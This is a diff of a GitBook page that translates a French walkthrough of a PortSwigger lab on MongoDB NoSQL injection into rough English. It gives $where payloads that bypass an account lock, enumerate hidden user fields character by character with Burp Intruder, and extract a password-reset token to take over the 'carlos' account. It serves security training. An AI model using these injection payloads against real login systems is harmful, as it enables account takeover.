@@ -1,31 +1,50 @@
 ---
+description: >-
+  Extraction of Unknown Fields with NoSQL Operators notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: database
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# Extraction of Unknown Fields with NoSQL Operators
 
-# Extraction de champs inconnus avec des opérateurs NoSQL
-
-### Exploiting NoSQL operator injection to extract unknown fields
+### Exploiting NoSQL Operator Injection to Extract Unknown Fields
 
 {% embed url="https://portswigger.net/web-security/nosql-injection/lab-nosql-injection-extract-unknown-fields" %}
 
-La fonctionnalité de recherche d’utilisateur de ce laboratoire repose sur une base de données NoSQL MongoDB. Elle est vulnérable à une injection NoSQL.\
-L’objectif est de se connecter en tant que **carlos**.
+The user search functionality of this lab is based on a MongoDB NoSQL database. She is vulnerable to a NoSQL injection. \
+The objective is to connect as **carlos**.
 
 <figure><img src="../../.gitbook/assets/{277C3925-0B53-477E-B629-508C83C44FBC}.png" alt=""><figcaption></figcaption></figure>
 
-#### Contexte initial
+#### Contexte Initial
 
-On dispose d’une fonctionnalité **Forgot password**.
+There is a feature **Forgot password**.
 
-La requête envoyée en POST vers `/forgot-password` ressemble à ceci :
+The query sent in POST to `/forgot-password` looks like this:
 
 ```bash
 csrf=55UFZpEwaPzlRg9d0CRKOf8OZ4GSm2jj&username=test
 ```
 
-### Test d’injection NoSQL sur le login
+### NoSQL Injection Test on Login
 
-Lors d’une tentative d’injection NoSQL sur le formulaire de connexion :
+When trying to inject NoSQL on the login form:
 
 ```json
 {
@@ -34,18 +53,18 @@ Lors d’une tentative d’injection NoSQL sur le formulaire de connexion :
 }
 ```
 
-Le compte est bloqué et le message suivant apparaît :
+The account is blocked and the following message appears:
 
 > Account locked: please reset your password
 
 <figure><img src="../../.gitbook/assets/{8AA0423A-572E-404D-B1FF-19C5A02F5754}.png" alt=""><figcaption></figcaption></figure>
 
-#### Contournement du blocage avec `$where`
+#### Blocking with `$where`
 
-On observe que l’ajout du champ `$where` est interprété par le serveur :
+It is observed that adding the `$where` field is interpreted by the server:
 
-* Si `$where` vaut `1` → le compte reste bloqué
-* Si `$where` vaut `0` → le blocage disparaît
+* If `$where` is `1` → account remains blocked
+* If `$where` is worth `0` → blocking disappears
 
 Exemple :
 
@@ -59,13 +78,13 @@ Exemple :
 }
 ```
 
-Cela confirme que l’opérateur `$where` est exécutable.
+This confirms that `$where` operator is executable.
 
 <figure><img src="../../.gitbook/assets/{B8651D6B-3F36-4CE2-AD49-CB8CB44017AE}.png" alt=""><figcaption></figcaption></figure>
 
-#### Limitation et changement de stratégie
+#### Limitation and Change of Strategy
 
-L’idée initiale serait d’utiliser `$where` pour vérifier directement le mot de passe, par exemple :
+The original idea would be to use `$where` to check the password directly, for example:
 
 ```json
 {
@@ -77,18 +96,18 @@ L’idée initiale serait d’utiliser `$where` pour vérifier directement le mo
 }
 ```
 
-Cependant, le compte étant verrouillé, cette approche n’est pas exploitable.\
-Il faut donc passer par une **réinitialisation de mot de passe**.
+However, as the account is locked, this approach is not usable. \
+You must therefore go through a **password reset**.
 
-#### Énumération des champs de l’objet utilisateur
+#### List User Object Fields
 
-On utilise `$where` pour énumérer les clés de l’objet utilisateur avec :
+`$where` is used to list user object keys with:
 
 ```javascript
 Object.keys(this)[0].match('^.{X}Y.*')
 ```
 
-Requête complète :
+Full request:
 
 ```json
 {
@@ -102,19 +121,19 @@ Requête complète :
 
 <figure><img src="../../.gitbook/assets/{626A5E1E-79DD-4597-B2F4-D52E1D7A1818}.png" alt=""><figcaption></figcaption></figure>
 
-* `X` : position du caractère (0 à 20)
+* `X`: character position (0-20)
 
 <figure><img src="../../.gitbook/assets/{B85296EB-95BD-4E53-936F-0741163612E0}.png" alt=""><figcaption></figcaption></figure>
 
-* `Y` : caractères testés (`a-z`, `A-Z`, `0-9`)
+* `Y`: tested characters (`a-z`, `A-Z`, `0-9`)
 
 <figure><img src="../../.gitbook/assets/{9219D408-EF68-4991-BDB1-05189A5307A2}.png" alt=""><figcaption></figcaption></figure>
 
-Attaque envoyée via **Intruder** avec **Cluster Bomb**
+Attack sent via **Intruder** with **Cluster Bomb**
 
-#### Résultats de l’énumération des champs
+#### Results of Field Enumeration
 
-En se basant sur la longueur de la réponse (**Content-Length**) :
+Based on the length of the response (**Content-Length**):
 
 * `Object.keys(this)[0]` → `id`
 
@@ -139,33 +158,33 @@ En se basant sur la longueur de la réponse (**Content-Length**) :
 * `Object.keys(this)[3]` → `email`
 * `Object.keys(this)[4]` → `passwordReset`
 
-> Le champ `passwordReset` n’apparaît que si une réinitialisation de mot de passe a été déclenchée pour **carlos**.
+" The `passwordReset` field only appears if a password reset has been triggered for **carlos**.
 
 ```javascript
 "$where": "Object.keys(this)[4].match('^.{X}Y.*')"
 ```
 
-#### Confirmation du champ `passwordReset`
+#### Confirmation Du Champ `passwordReset`
 
 <figure><img src="../../.gitbook/assets/image (86).png" alt=""><figcaption></figcaption></figure>
 
-Accès à l’endpoint :
+Access to the endpoint:
 
 ```bash
 /forgot-password?passwordReset=
 ```
 
-Réponse :
+Answer:
 
 > Invalid token
 
-Le champ existe bien
+The field exists
 
 <figure><img src="../../.gitbook/assets/{278D99E9-61E8-4B8A-A82A-2676DB490B81}.png" alt=""><figcaption></figcaption></figure>
 
-#### Énumération du token `passwordReset`
+#### List of Token `passwordReset`
 
-On passe ensuite à l’extraction de la valeur du token :
+The value of the token is then extracted:
 
 ```javascript
 "$where": "this.passwordReset.match('^.{X}Y.*')"
@@ -181,16 +200,16 @@ On passe ensuite à l’extraction de la valeur du token :
 }
 ```
 
-* `X` : position du caractère
-* `Y` : caractères possibles
+* `X`: character position
+* `Y`: possible characters
 
 <figure><img src="../../.gitbook/assets/{A83C7CEC-440F-4296-9542-64CFD169FC13}.png" alt=""><figcaption></figcaption></figure>
 
 * Envoi via **Intruder** (Cluster Bomb)
 
-#### Résultat
+#### Result
 
-Le token de réinitialisation de **carlos** est récupéré :
+The **carlos** reset token is recovered:
 
 ```bash
 5d252f7e28f468ee
@@ -198,8 +217,8 @@ Le token de réinitialisation de **carlos** est récupéré :
 
 <figure><img src="../../.gitbook/assets/{A83C7CEC-440F-4296-9542-64CFD169FC13}.png" alt=""><figcaption></figcaption></figure>
 
-#### Exploitation finale
+#### Exploitation Finale
 
-Avec ce token, il est possible d’accéder à la fonctionnalité de réinitialisation du mot de passe et de définir un nouveau mot de passe pour **carlos**, permettant ainsi de se connecter à son compte et de valider le laboratoire.
+With this token, you can access the password reset feature and set a new password for **carlos**, allowing you to log in to your account and validate the lab.
 
 <figure><img src="../../.gitbook/assets/{C19B93CE-1FAA-4E77-858C-B69A6E6450CC}.png" alt=""><figcaption></figcaption></figure>
